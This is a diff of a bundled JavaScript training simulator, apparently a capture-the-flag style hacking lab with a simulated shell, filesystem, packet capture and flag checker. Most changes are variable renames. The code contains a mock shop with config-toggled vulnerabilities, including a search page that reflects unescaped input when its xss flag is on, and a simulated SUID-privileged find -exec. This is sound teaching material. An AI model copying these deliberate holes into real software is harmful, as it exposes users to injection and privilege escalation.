@@ -88,11 +88,11 @@
     const IS_VIEW = ArrayBuffer.isView;
     const HAS_OWN = Object.prototype.hasOwnProperty;
     const GET_TAG = Object.getOwnPropertyDescriptor(GET_PROTOTYPE(U8_PROTOTYPE), Symbol.toStringTag).get;
-    const oneShot = (msg, opts) => (
+    const oneShot = (msg, opts2) => (
       // These intrinsic checks cannot invoke input-controlled code: Proxies fail isView before
       // getPrototypeOf, while subclasses, Buffer, cross-realm views, and forged metadata stay on the
       // stateful path. Passing all checks guarantees a plain Uint8Array, so abytes(msg) is skipped.
-      onlyDefaultOpts && opts !== void 0 || !IS_VIEW(msg) || GET_PROTOTYPE(msg) !== U8_PROTOTYPE || GET_TAG.call(msg) !== "Uint8Array" || HAS_OWN.call(msg, "length") || HAS_OWN.call(msg, "buffer") || HAS_OWN.call(msg, "byteOffset") || HAS_OWN.call(msg, "byteLength") || msg.length > maxLen ? stateful(msg, opts) : direct(msg, msg.length)
+      onlyDefaultOpts && opts2 !== void 0 || !IS_VIEW(msg) || GET_PROTOTYPE(msg) !== U8_PROTOTYPE || GET_TAG.call(msg) !== "Uint8Array" || HAS_OWN.call(msg, "length") || HAS_OWN.call(msg, "buffer") || HAS_OWN.call(msg, "byteOffset") || HAS_OWN.call(msg, "byteLength") || msg.length > maxLen ? stateful(msg, opts2) : direct(msg, msg.length)
     );
     return Object.freeze(Object.assign(oneShot, stateful));
   }
@@ -101,14 +101,14 @@
     hashC.outputLen = tmp.outputLen;
     hashC.blockLen = tmp.blockLen;
     hashC.canXOF = tmp.canXOF;
-    hashC.create = (opts) => hashCons(opts);
+    hashC.create = (opts2) => hashCons(opts2);
     if (info)
       Object.assign(hashC, info);
     return Object.freeze(hashC);
   }
   function _createHasher(hashCons, info) {
-    const hashC = (msg, opts) => {
-      const h2 = hashCons(opts);
+    const hashC = (msg, opts2) => {
+      const h2 = hashCons(opts2);
       try {
         return h2.update(msg).digest();
       } catch (error) {
@@ -500,20 +500,20 @@
     718787259,
     3951481745
   ]);
-  var md5F = (a, b, c2, d, x, s2) => {
-    const F = (a + x | 0) + (d ^ b & (c2 ^ d)) | 0;
+  var md5F = (a, b, c3, d, x, s2) => {
+    const F = (a + x | 0) + (d ^ b & (c3 ^ d)) | 0;
     return b + (F << s2 | F >>> 32 - s2) | 0;
   };
-  var md5G = (a, b, c2, d, x, s2) => {
-    const F = (a + x | 0) + (b & d ^ c2 & ~d) | 0;
+  var md5G = (a, b, c3, d, x, s2) => {
+    const F = (a + x | 0) + (b & d ^ c3 & ~d) | 0;
     return b + (F << s2 | F >>> 32 - s2) | 0;
   };
-  var md5H = (a, b, c2, d, x, s2) => {
-    const F = (a + x | 0) + (b ^ (c2 ^ d)) | 0;
+  var md5H = (a, b, c3, d, x, s2) => {
+    const F = (a + x | 0) + (b ^ (c3 ^ d)) | 0;
     return b + (F << s2 | F >>> 32 - s2) | 0;
   };
-  var md5I = (a, b, c2, d, x, s2) => {
-    const F = (a + x | 0) + (c2 ^ (b | ~d)) | 0;
+  var md5I = (a, b, c3, d, x, s2) => {
+    const F = (a + x | 0) + (c3 ^ (b | ~d)) | 0;
     return b + (F << s2 | F >>> 32 - s2) | 0;
   };
   var MD5_IV = /* @__PURE__ */ SHA1_IV.slice(0, 4);
@@ -946,7 +946,7 @@
   var sha2562 = (s2) => bytesToHex(sha256(enc(s2)));
   var sha5122 = (s2) => bytesToHex(sha512(enc(s2)));
   var b64e = (s2) => btoa(String.fromCharCode(...enc(s2)));
-  var b64d = (s2) => new TextDecoder().decode(Uint8Array.from(atob(s2.replace(/\s+/g, "")), (c2) => c2.charCodeAt(0)));
+  var b64d = (s2) => new TextDecoder().decode(Uint8Array.from(atob(s2.replace(/\s+/g, "")), (c3) => c3.charCodeAt(0)));
   var col = (n) => (s2) => `\x1B[${n}m${s2}\x1B[0m`;
   var c = { red: col(31), green: col(32), yellow: col(33), blue: col(34), magenta: col(35), cyan: col(36), dim: col(90), accent: col(95), bold: col(1) };
   var DESKTOP = { theme: "BlackArch-red" };
@@ -958,21 +958,21 @@
   var rand = (a, b) => a + Math.floor(Math.random() * (b - a + 1));
   var MON = ["Jan", "Feb", "Mar", "Apr", "May", "Jun", "Jul", "Aug", "Sep", "Oct", "Nov", "Dec"];
   var p2 = (n) => String(n).padStart(2, "0");
-  var hms = (t) => {
-    const d = new Date(t);
+  var hms = (t2) => {
+    const d = new Date(t2);
     return `${p2(d.getHours())}:${p2(d.getMinutes())}:${p2(d.getSeconds())}`;
   };
-  var syslogDate = (t) => {
-    const d = new Date(t);
-    return `${MON[d.getMonth()]} ${String(d.getDate()).padStart(2)} ${hms(t)}`;
+  var syslogDate = (t2) => {
+    const d = new Date(t2);
+    return `${MON[d.getMonth()]} ${String(d.getDate()).padStart(2)} ${hms(t2)}`;
   };
-  var lsDate = (t) => {
-    const d = new Date(t);
+  var lsDate = (t2) => {
+    const d = new Date(t2);
     return `${MON[d.getMonth()]} ${String(d.getDate()).padStart(2)} ${p2(d.getHours())}:${p2(d.getMinutes())}`;
   };
-  var clfDate = (t) => {
-    const d = new Date(t);
-    return `${p2(d.getDate())}/${MON[d.getMonth()]}/${d.getFullYear()}:${hms(t)} +0000`;
+  var clfDate = (t2) => {
+    const d = new Date(t2);
+    return `${p2(d.getDate())}/${MON[d.getMonth()]}/${d.getFullYear()}:${hms(t2)} +0000`;
   };
   var isIp = (s2) => /^\d{1,3}(\.\d{1,3}){3}$/.test(s2);
   var net24 = (ip) => ip.split(".").slice(0, 3).join(".");
@@ -1028,14 +1028,14 @@ $db_pass = "${o.dbPass || "Gravel-Otter-19"}";
       };
     }
     reload(h2) {
-      const c2 = h2.parseConf("/etc/shop/shop.conf");
-      this.vuln = { sqli: c2.unsafe_sql === "yes", xss: c2.escape_html === "no", cmdi: c2.ping_tool === "on", idor: c2.check_invoice_owner === "no", lfi: c2.safe_downloads === "no" };
+      const c3 = h2.parseConf("/etc/shop/shop.conf");
+      this.vuln = { sqli: c3.unsafe_sql === "yes", xss: c3.escape_html === "no", cmdi: c3.ping_tool === "on", idor: c3.check_invoice_owner === "no", lfi: c3.safe_downloads === "no" };
     }
-    page(title, body, s2) {
-      return `<!doctype html><title>${esc(title)}</title><style>${CSS}</style><header><b>Tayri Gear</b><a href="/">Shop</a><a href="/reviews">Reviews</a><a href="/search">Search</a>${s2 ? `<a href="/invoice?id=${this.db.exec("SELECT id FROM invoices WHERE owner=?", [s2.name])[0]?.values[0][0] ?? 1041}">My invoice</a>${s2.role === "admin" ? '<a href="/admin">Admin</a>' : ""}<a href="/logout">Log out ${esc(s2.name)}</a>` : '<a href="/login">Log in</a>'}</header><main>${body}</main>`;
+    page(title, body2, s2) {
+      return `<!doctype html><title>${esc(title)}</title><style>${CSS}</style><header><b>Tayri Gear</b><a href="/">Shop</a><a href="/reviews">Reviews</a><a href="/search">Search</a>${s2 ? `<a href="/invoice?id=${this.db.exec("SELECT id FROM invoices WHERE owner=?", [s2.name])[0]?.values[0][0] ?? 1041}">My invoice</a>${s2.role === "admin" ? '<a href="/admin">Admin</a>' : ""}<a href="/logout">Log out ${esc(s2.name)}</a>` : '<a href="/login">Log in</a>'}</header><main>${body2}</main>`;
     }
     async handle(q, h2) {
-      const s2 = this.sess[q.cookies.session], P = (t, b, x = {}) => ({ body: this.page(t, b, s2), ...x }), go = (to, hd = {}) => ({ status: 302, headers: { Location: to, ...hd }, body: "" });
+      const s2 = this.sess[q.cookies.session], P = (t2, b, x = {}) => ({ body: this.page(t2, b, s2), ...x }), go = (to, hd = {}) => ({ status: 302, headers: { Location: to, ...hd }, body: "" });
       const tidy = (x) => esc(x);
       switch (q.path.replace(/(.)\/$/, "$1")) {
         case "/":
@@ -1082,9 +1082,9 @@ Query: ${tidy(glued)}</div>`), { status: 500 });
           delete this.sess[q.cookies.session];
           return go("/", { "Set-Cookie": "session=" });
         case "/search": {
-          const t = q.q.q || "";
-          const r = rows(this.db, "SELECT id,name,price FROM products WHERE name LIKE ?", ["%" + t + "%"]);
-          return P("Search", `<h1>Search</h1><form action="/search"><input name="q" value="${tidy(t)}" aria-label="Search"> <button>Search</button></form>${t ? `<p>Results for: ${this.vuln.xss ? t : tidy(t)}</p><ul>${r.rows.map((x) => `<li>${tidy(x[1])}, ${tidy(x[2])}</li>`).join("") || "<li>No matches</li>"}</ul>` : ""}`);
+          const t2 = q.q.q || "";
+          const r = rows(this.db, "SELECT id,name,price FROM products WHERE name LIKE ?", ["%" + t2 + "%"]);
+          return P("Search", `<h1>Search</h1><form action="/search"><input name="q" value="${tidy(t2)}" aria-label="Search"> <button>Search</button></form>${t2 ? `<p>Results for: ${this.vuln.xss ? t2 : tidy(t2)}</p><ul>${r.rows.map((x) => `<li>${tidy(x[1])}, ${tidy(x[2])}</li>`).join("") || "<li>No matches</li>"}</ul>` : ""}`);
         }
         case "/reviews": {
           if (q.method === "POST") {
@@ -1163,7 +1163,7 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
       else if (v === true) e.setAttribute(k, "");
       else if (v !== false && v != null) e.setAttribute(k, v);
     }
-    for (const c2 of kids.flat()) if (c2 != null && c2 !== false) e.append(c2.nodeType ? c2 : document.createTextNode(String(c2)));
+    for (const c3 of kids.flat()) if (c3 != null && c3 !== false) e.append(c3.nodeType ? c3 : document.createTextNode(String(c3)));
     return e;
   }
   var el = (sel, r = document) => r.querySelector(sel);
@@ -1190,7 +1190,7 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
   }
   function md(s2) {
     return String(s2).split("\n\n").map(
-      (p) => "<p>" + esc2(p).replace(/`([^`]+)`/g, (_, c2) => `<code>${c2}</code>`).replace(/\*\*([^*]+)\*\*/g, "<strong>$1</strong>").replace(/^-\s/, "\u2022 ").replace(/\n-\s/g, "<br>\u2022 ").replace(/\n/g, "<br>") + "</p>"
+      (p) => "<p>" + esc2(p).replace(/`([^`]+)`/g, (_, c3) => `<code>${c3}</code>`).replace(/\*\*([^*]+)\*\*/g, "<strong>$1</strong>").replace(/^-\s/, "\u2022 ").replace(/\n-\s/g, "<br>\u2022 ").replace(/\n/g, "<br>") + "</p>"
     ).join("");
   }
   var fmtClock = (d = /* @__PURE__ */ new Date()) => `${String(d.getHours()).padStart(2, "0")}:${String(d.getMinutes()).padStart(2, "0")}`;
@@ -1223,6 +1223,8 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
     arch: LOGO,
     term: s('<rect x="3" y="4" width="18" height="16" rx="2"/><path d="M7 9l3 3-3 3M13 15h4"/>'),
     book: s('<path d="M4 5a2 2 0 0 1 2-2h13v16H6a2 2 0 0 0-2 2z"/><path d="M19 3v18"/>'),
+    glossary: s('<path d="M4 4h11a3 3 0 0 1 3 3v13H7a3 3 0 0 1-3-3z"/><path d="M8 15l3-7 3 7M9 13h4"/>'),
+    back: s('<path d="M15 5l-7 7 7 7"/>'),
     target: s('<circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="4"/><circle cx="12" cy="12" r="1"/>'),
     shield: s('<path d="M12 3l7 3v6c0 4.5-3 7.5-7 9-4-1.5-7-4.5-7-9V6z"/><path d="M9 12l2 2 4-4"/>'),
     swords: s('<path d="M14.5 3H19v4.5L8 18.5 4.5 15z"/><path d="M9.5 3H5v4.5L16 18.5 19.5 15z"/>'),
@@ -1259,9 +1261,9 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
   var dirname = (p) => p.replace(/\/[^/]*$/, "") || "/";
   var basename = (p) => p.replace(/.*\//, "") || "/";
   var FS = class {
-    constructor(t = Date.now()) {
-      this.t = t;
-      this.n = /* @__PURE__ */ new Map([["/", { type: "d", mode: 493, owner: "root", group: "root", mtime: t }]]);
+    constructor(t2 = Date.now()) {
+      this.t = t2;
+      this.n = /* @__PURE__ */ new Map([["/", { type: "d", mode: 493, owner: "root", group: "root", mtime: t2 }]]);
     }
     get(p) {
       return this.n.get(p);
@@ -1443,8 +1445,8 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
   var UDP = /* @__PURE__ */ new Set(["DNS", "NTP", "UDP"]);
   var l4 = (p) => p.proto === "ARP" ? "arp" : p.proto === "ICMP" ? "icmp" : UDP.has(p.proto) ? "udp" : "tcp";
   var plenOf = (p) => p.len ?? (p.data || "").length;
-  function stamp(t) {
-    return `${hms(t)}.${String(Math.floor(t % 1e3 * 1e3)).padStart(6, "0")}`;
+  function stamp(t2) {
+    return `${hms(t2)}.${String(Math.floor(t2 % 1e3 * 1e3)).padStart(6, "0")}`;
   }
   function fmtPkt(p) {
     if (p.proto === "ARP") return `ARP, ${p.info}, length 28`;
@@ -1478,19 +1480,19 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
     const T = src.match(/\(|\)|&&|\|\||!|[^\s()!]+/g);
     let i = 0;
     const prim = () => {
-      const t = T[i++];
-      if (t == null) bad();
-      if (t === "(") {
+      const t2 = T[i++];
+      if (t2 == null) bad();
+      if (t2 === "(") {
         const e2 = expr();
         if (T[i++] !== ")") bad();
         return e2;
       }
-      if (t === "not" || t === "!") {
+      if (t2 === "not" || t2 === "!") {
         const e2 = prim();
         return (p) => !e2(p);
       }
-      if (t[0] === "@") return tests[+t.slice(1)];
-      let proto = null, dir = null, k = t;
+      if (t2[0] === "@") return tests[+t2.slice(1)];
+      let proto = null, dir = null, k = t2;
       if (["tcp", "udp", "icmp", "arp", "ip"].includes(k)) {
         proto = k;
         if (!["src", "dst", "host", "net", "port", "portrange"].includes(T[i])) return (p) => proto === "ip" ? p.proto !== "ARP" : l4(p) === proto;
@@ -1563,27 +1565,27 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
       return this;
     }
     /* one TCP conversation: handshake, data, close. msgs: [fromClient, info, data, len] */
-    tcp(at, c2, s2, sport2, dport, proto = "TCP", msgs = [], gap = 18) {
-      let t = at, a = 1, b = 1;
-      const C = { src: c2, dst: s2, sport: sport2, dport }, S = { src: s2, dst: c2, sport: dport, dport: sport2 };
+    tcp(at, c3, s2, sport2, dport, proto = "TCP", msgs = [], gap = 18) {
+      let t2 = at, a = 1, b = 1;
+      const C = { src: c3, dst: s2, sport: sport2, dport }, S = { src: s2, dst: c3, sport: dport, dport: sport2 };
       const seq = 1e5 + sport2 * 7919 % 8e5;
-      this.add(t, { ...C, proto: "TCP", flags: "S", seq });
-      this.add(t += gap, { ...S, proto: "TCP", flags: "S.", seq: seq + 5077, ack: seq + 1 });
-      this.add(t += gap, { ...C, proto: "TCP", flags: ".", seq: 1 });
+      this.add(t2, { ...C, proto: "TCP", flags: "S", seq });
+      this.add(t2 += gap, { ...S, proto: "TCP", flags: "S.", seq: seq + 5077, ack: seq + 1 });
+      this.add(t2 += gap, { ...C, proto: "TCP", flags: ".", seq: 1 });
       for (const [mine3, info, data, len] of msgs) {
         const n = len ?? data.length;
-        this.add(t += gap, { ...mine3 ? C : S, proto, flags: "P.", info, data, len: n, seq: mine3 ? a : b, ack: mine3 ? b : a });
+        this.add(t2 += gap, { ...mine3 ? C : S, proto, flags: "P.", info, data, len: n, seq: mine3 ? a : b, ack: mine3 ? b : a });
         if (mine3) a += n;
         else b += n;
-        this.add(t += gap / 2, { ...mine3 ? S : C, proto: "TCP", flags: ".", seq: mine3 ? b : a, ack: mine3 ? a : b });
+        this.add(t2 += gap / 2, { ...mine3 ? S : C, proto: "TCP", flags: ".", seq: mine3 ? b : a, ack: mine3 ? a : b });
       }
-      this.add(t += gap, { ...C, proto: "TCP", flags: "F.", seq: a, ack: b });
-      this.add(t += gap, { ...S, proto: "TCP", flags: "F.", seq: b, ack: a + 1 });
+      this.add(t2 += gap, { ...C, proto: "TCP", flags: "F.", seq: a, ack: b });
+      this.add(t2 += gap, { ...S, proto: "TCP", flags: "F.", seq: b, ack: a + 1 });
       return this;
     }
-    tls(at, c2, s2, sport2, name, sizes = [612, 1380]) {
+    tls(at, c3, s2, sport2, name, sizes = [612, 1380]) {
       const noise = (n) => Array.from({ length: n }, (_, i) => String.fromCharCode(161 + (i * 37 + sport2) % 90)).join("");
-      return this.tcp(at, c2, s2, sport2, 443, "TLSv1.3", [[true, "Client Hello", `${noise(20)}\0${name}\0${noise(30)}`, 517], [false, "Server Hello", noise(70), 1420], ...sizes.map((n, i) => [i % 2 === 0, "Application Data", noise(60), n])]).name(name);
+      return this.tcp(at, c3, s2, sport2, 443, "TLSv1.3", [[true, "Client Hello", `${noise(20)}\0${name}\0${noise(30)}`, 517], [false, "Server Hello", noise(70), 1420], ...sizes.map((n, i) => [i % 2 === 0, "Application Data", noise(60), n])]).name(name);
     }
     name(n) {
       for (let i = this.P.length - 1; i >= 0; i--) if (this.P[i].info === "Client Hello") {
@@ -1592,10 +1594,10 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
       }
       return this;
     }
-    dns(at, c2, ns, name, ans, type = "A") {
+    dns(at, c3, ns, name, ans, type = "A") {
       const id = ++this.id, sport2 = 4e4 + id % 2e4;
-      this.add(at, { src: c2, dst: ns, sport: sport2, dport: 53, proto: "DNS", qname: name, qtype: type, info: `${id}+ ${type}? ${name}. (${name.length + 18})`, len: name.length + 18 });
-      return this.add(at + 9, { src: ns, dst: c2, sport: 53, dport: sport2, proto: "DNS", qname: name, qtype: type, reply: true, info: `${id} ${ans ? `1/0/0 ${type} ${ans}` : "NXDomain 0/1/0"} (${name.length + 34})`, len: name.length + 34 });
+      this.add(at, { src: c3, dst: ns, sport: sport2, dport: 53, proto: "DNS", qname: name, qtype: type, info: `${id}+ ${type}? ${name}. (${name.length + 18})`, len: name.length + 18 });
+      return this.add(at + 9, { src: ns, dst: c3, sport: 53, dport: sport2, proto: "DNS", qname: name, qtype: type, reply: true, info: `${id} ${ans ? `1/0/0 ${type} ${ans}` : "NXDomain 0/1/0"} (${name.length + 34})`, len: name.length + 34 });
     }
     done() {
       return this.P.sort((a, b) => a.t - b.t);
@@ -1643,31 +1645,31 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
     };
     const get2 = (f2) => MULTI[f2] || (TSHARK_FIELDS[f2] ? [f2] : bad(`"${f2}" is not a field this tshark knows`));
     const prim = () => {
-      const t = T[i++];
-      if (t == null) bad();
-      if (t === "(") {
+      const t2 = T[i++];
+      if (t2 == null) bad();
+      if (t2 === "(") {
         const e2 = expr();
         if (T[i++] !== ")") bad();
         return e2;
       }
-      if (t === "!" || t === "not") {
+      if (t2 === "!" || t2 === "not") {
         const e2 = prim();
         return (p, a) => !e2(p, a);
       }
       const op = T[i];
       if (["==", "!=", ">", "<", ">=", "<=", "eq", "contains"].includes(op)) {
         i++;
-        const F2 = get2(t), v = (T[i++] ?? bad()).replace(/^"|"$/g, "");
+        const F2 = get2(t2), v = (T[i++] ?? bad()).replace(/^"|"$/g, "");
         const cmp = { "==": (a) => String(a) === v, eq: (a) => String(a) === v, contains: (a) => String(a).includes(v), ">": (a) => a !== "" && +a > +v, "<": (a) => a !== "" && +a < +v, ">=": (a) => a !== "" && +a >= +v, "<=": (a) => a !== "" && +a <= +v };
         return op === "!=" ? (p, a) => F2.every((f2) => String(TSHARK_FIELDS[f2](p, a)) !== v) : (p, a) => F2.some((f2) => cmp[op](TSHARK_FIELDS[f2](p, a)));
       }
-      if (t === "http.request") return (p) => TSHARK_FIELDS["http.request.method"](p) !== "";
-      if (t === "http.response") return (p) => TSHARK_FIELDS["http.response.code"](p) !== "";
-      if (["tcp", "udp", "icmp", "arp"].includes(t)) return (p) => l4(p) === t;
-      if (t === "ip") return (p) => p.proto !== "ARP";
-      if (["http", "dns"].includes(t)) return (p) => p.proto === t.toUpperCase();
-      if (t === "tls") return (p) => p.proto.startsWith("TLS");
-      const F = get2(t);
+      if (t2 === "http.request") return (p) => TSHARK_FIELDS["http.request.method"](p) !== "";
+      if (t2 === "http.response") return (p) => TSHARK_FIELDS["http.response.code"](p) !== "";
+      if (["tcp", "udp", "icmp", "arp"].includes(t2)) return (p) => l4(p) === t2;
+      if (t2 === "ip") return (p) => p.proto !== "ARP";
+      if (["http", "dns"].includes(t2)) return (p) => p.proto === t2.toUpperCase();
+      if (t2 === "tls") return (p) => p.proto.startsWith("TLS");
+      const F = get2(t2);
       return (p, a) => F.some((f2) => TSHARK_FIELDS[f2](p, a) !== "");
     };
     const and = () => {
@@ -1893,10 +1895,10 @@ ${n.addrs.map((q) => `    inet ${c.cyan(q.ip)}/${q.plen} brd ${cidr(`${q.ip}/${q
     });
     def2("ping", async (x) => {
       const { f: f2, _ } = opt2(x.args, "c W i");
-      const t = _[0];
-      if (!t) throw E2("usage: ping [-c count] host");
-      const w = x.w, ip = w.resolve(t, x.h);
-      if (!ip) throw E2(`ping: ${t}: ${w.strictDns ? "Temporary failure in name resolution" : "Name or service not known"}`, 2);
+      const t2 = _[0];
+      if (!t2) throw E2("usage: ping [-c count] host");
+      const w = x.w, ip = w.resolve(t2, x.h);
+      if (!ip) throw E2(`ping: ${t2}: ${w.strictDns ? "Temporary failure in name resolution" : "Name or service not known"}`, 2);
       const self = ip === "127.0.0.1" || x.h.ips.includes(ip);
       let trip = null, up, ttl = 63, why = "";
       if (w.routed && !self) {
@@ -1910,13 +1912,13 @@ ${n.addrs.map((q) => `    inet ${c.cyan(q.ip)}/${q.plen} brd ${cidr(`${q.ip}/${q
         up = h2 && !h2.down && !h2.isolated && (h2 === x.h || x.h.ips.some((i) => w.routable(i, ip)));
         if (up && h2 !== x.h) w.learn(x.h, ip);
       }
-      x.out(`PING ${t} (${ip}) 56(84) bytes of data.
+      x.out(`PING ${t2} (${ip}) 56(84) bytes of data.
 `);
       const n = +(f2.c || 1e6);
       let ok2 = 0, sent = 0;
       const src = self ? ip : trip?.src || w.srcIp(x.h, ip);
       const sum = () => x.out(`
---- ${t} ping statistics ---
+--- ${t2} ping statistics ---
 ${sent} packets transmitted, ${ok2} received, ${sent ? Math.round(100 - ok2 / sent * 100) : 0}% packet loss
 `);
       try {
@@ -1938,10 +1940,10 @@ ${sent} packets transmitted, ${ok2} received, ${sent ? Math.round(100 - ok2 / se
     });
     def2("traceroute tracepath mtr", async (x) => {
       const { _ } = opt2(x.args, "m w q");
-      const t = _[0], w = x.w;
-      if (!t) throw E2("usage: traceroute host");
-      const ip = w.resolve(t, x.h);
-      if (!ip) throw E2(`${t}: Name or service not known`, 2);
+      const t2 = _[0], w = x.w;
+      if (!t2) throw E2("usage: traceroute host");
+      const ip = w.resolve(t2, x.h);
+      if (!ip) throw E2(`${t2}: Name or service not known`, 2);
       let T;
       if (w.routed) T = w.trip(x.h, ip, "icmp");
       else {
@@ -1949,7 +1951,7 @@ ${sent} packets transmitted, ${ok2} received, ${sent ? Math.round(100 - ok2 / se
         T = { ok: ok2, hops: [...near ? [] : [{ ip: `${net24(x.h.ips[0])}.1` }], ...ok2 ? [{ ip, host: h2 }] : []], why: "silent" };
       }
       if (!T.ok && T.why === "noroute" && T.at === x.h) throw E2("connect: Network is unreachable", 2);
-      x.out(`traceroute to ${t} (${ip}), 30 hops max, 60 byte packets
+      x.out(`traceroute to ${t2} (${ip}), 30 hops max, 60 byte packets
 `);
       let n = 0;
       const ms = () => `${(0.3 + n * 0.5 + Math.random() * 0.3).toFixed(3)} ms`;
@@ -2192,7 +2194,7 @@ Node 1: ${a.dst}:${a.dport}
       x.out("Checking your work...\n");
       await x.sleep(400);
       const R = await m2.audit(x.w);
-      R.forEach(([ok2, t]) => x.out(`${ok2 ? c.green("[ ok ]") : c.red("[fail]")} ${t}
+      R.forEach(([ok2, t2]) => x.out(`${ok2 ? c.green("[ ok ]") : c.red("[fail]")} ${t2}
 `));
       if (!R.every((r) => r[0])) {
         x.out(`
@@ -2211,7 +2213,7 @@ Everything passes. Your flag: ${m2._flag}
 
   // src/engine/commands.js
   var COMMANDS = {};
-  var def = (names, run, o = {}) => names.split(" ").forEach((n) => {
+  var def = (names2, run, o = {}) => names2.split(" ").forEach((n) => {
     COMMANDS[n] = { run, ...o };
   });
   var E = (m2, code3) => new ShErr(m2, code3);
@@ -2419,9 +2421,9 @@ ${m2.e.map((l) => "    " + c.cyan(l)).join("\n")}
       let at = x.fs.read(p).length;
       for (; ; ) {
         await x.sleep(300);
-        const t = x.fs.read(p);
-        if (t.length > at) x.out(t.slice(at));
-        at = t.length;
+        const t2 = x.fs.read(p);
+        if (t2.length > at) x.out(t2.slice(at));
+        at = t2.length;
       }
     }
   });
@@ -2479,23 +2481,23 @@ ${m2.e.map((l) => "    " + c.cyan(l)).join("\n")}
         const re = new RegExp("^" + a.shift().replace(/[.+^${}()|[\]\\]/g, "\\$&").replace(/\*/g, ".*").replace(/\?/g, ".") + "$", k === "-iname" ? "i" : "");
         T.push((p) => re.test(basename(p)));
       } else if (k === "-type") {
-        const t = a.shift();
-        T.push((p, n) => n.type === t);
+        const t2 = a.shift();
+        T.push((p, n) => n.type === t2);
       } else if (k === "-user") {
-        const t = a.shift();
-        T.push((p, n) => n.owner === t);
+        const t2 = a.shift();
+        T.push((p, n) => n.owner === t2);
       } else if (k === "-perm") {
-        const t = a.shift(), all = /^[-/]/.test(t), s2 = t.replace(/^[-/]/, "");
+        const t2 = a.shift(), all = /^[-/]/.test(t2), s2 = t2.replace(/^[-/]/, "");
         const m2 = /^[0-7]+$/.test(s2) ? parseInt(s2, 8) : /u[=+]s/.test(s2) ? 2048 : /o[=+]w/.test(s2) ? 2 : 0;
         T.push((p, n) => all ? (n.mode & m2) === m2 : n.mode === m2);
       } else if (k === "-writable") T.push((p) => x.fs.can(x.u, p, "w"));
       else if (k === "-readable") T.push((p) => x.fs.can(x.u, p, "r"));
       else if (k === "-mmin") {
-        const t = +a.shift().replace("-", "");
-        T.push((p, n) => Date.now() - n.mtime < t * 6e4);
+        const t2 = +a.shift().replace("-", "");
+        T.push((p, n) => Date.now() - n.mtime < t2 * 6e4);
       } else if (k === "-mtime") {
-        const t = +a.shift().replace("-", "");
-        T.push((p, n) => Date.now() - n.mtime < t * 864e5);
+        const t2 = +a.shift().replace("-", "");
+        T.push((p, n) => Date.now() - n.mtime < t2 * 864e5);
       } else if (k === "-delete") del = true;
       else if (k === "-exec") {
         exec = [];
@@ -2525,7 +2527,7 @@ ${m2.e.map((l) => "    " + c.cyan(l)).join("\n")}
           x.err(`find: '${show.replace("//", "/")}': Permission denied
 `);
         }
-        if (!T.every((t) => t(p, n))) continue;
+        if (!T.every((t2) => t2(p, n))) continue;
         if (exec) {
           const d = x.sh.frames.length;
           await x.call(exec.map((e) => e.replace("{}", p)), x.u.suid && exec.includes("-p") ? x.u.suid : x.u);
@@ -2625,17 +2627,17 @@ ${m2.e.map((l) => "    " + c.cyan(l)).join("\n")}
     const ere = f2.E || f2.r;
     const S = [];
     for (const part of prog.split(/;(?![^/]*\/[gip]*$)/)) {
-      const t = part.trim();
+      const t2 = part.trim();
       let k;
-      if (k = t.match(/^(?:\/(.+?)\/)?s(.)((?:\\.|(?!\2).)*)\2((?:\\.|(?!\2).)*)\2([gip]*)$/)) {
+      if (k = t2.match(/^(?:\/(.+?)\/)?s(.)((?:\\.|(?!\2).)*)\2((?:\\.|(?!\2).)*)\2([gip]*)$/)) {
         const re = rx(ere ? k[3] : bre(k[3]), (k[5].includes("g") ? "g" : "") + (k[5].includes("i") ? "i" : "")), to = k[4].replace(/\$/g, "$$$$").replace(/\\(\d)/g, "$$$1").replace(/&/g, "$$&").replace(/\\(.)/g, "$1"), g = k[1] && rx(k[1]);
         S.push((l) => !g || g.test(l) ? l.replace(re, to) : l);
-      } else if (k = t.match(/^\/(.+)\/d$/)) {
+      } else if (k = t2.match(/^\/(.+)\/d$/)) {
         const re = rx(ere ? k[1] : bre(k[1]));
         S.push((l) => re.test(l) ? null : l);
-      } else if (k = t.match(/^(\d+)(?:,(\d+))?d$/)) S.push((l, i) => i >= +k[1] && i <= +(k[2] || k[1]) ? null : l);
-      else if ((k = t.match(/^(\d+)(?:,(\d+))?p$/)) && f2.n) S.push((l, i) => i >= +k[1] && i <= +(k[2] || k[1]) ? l : null);
-      else throw E(`sed: unsupported expression: ${t}`);
+      } else if (k = t2.match(/^(\d+)(?:,(\d+))?d$/)) S.push((l, i) => i >= +k[1] && i <= +(k[2] || k[1]) ? null : l);
+      else if ((k = t2.match(/^(\d+)(?:,(\d+))?p$/)) && f2.n) S.push((l, i) => i >= +k[1] && i <= +(k[2] || k[1]) ? l : null);
+      else throw E(`sed: unsupported expression: ${t2}`);
     }
     const go = (s2) => lines(s2).map((l, i) => S.reduce((a, g) => a === null ? null : g(a, i + 1), l)).filter((l) => l !== null).join("\n") + "\n";
     if (f2.i) for (const p of _) x.write(p, go(x.read(p)));
@@ -2685,9 +2687,9 @@ ${m2.e.map((l) => "    " + c.cyan(l)).join("\n")}
       if (n.type === "d" && !move && !/r|R|a/.test(x.args.join("").match(/-\w+/)?.[0] || "")) throw E(`cp: -r not specified; omitting directory '${a}'`);
       if (!x.fs.canCreate(x.u, to)) throw E(`${x.name}: cannot create regular file '${to}': Permission denied`);
       for (const p of x.fs.walk(s2)) {
-        const m2 = x.fs.get(p), t = to + p.slice(s2.length);
-        if (m2.type === "d") x.fs.mkdirp(t, { owner: x.u.name });
-        else x.fs.put(t, m2.content, move ? { ...m2, mtime: m2.mtime } : { mode: m2.mode & 511, owner: x.u.name, group: x.u.name });
+        const m2 = x.fs.get(p), t2 = to + p.slice(s2.length);
+        if (m2.type === "d") x.fs.mkdirp(t2, { owner: x.u.name });
+        else x.fs.put(t2, m2.content, move ? { ...m2, mtime: m2.mtime } : { mode: m2.mode & 511, owner: x.u.name, group: x.u.name });
       }
       if (move) x.fs.rm(s2);
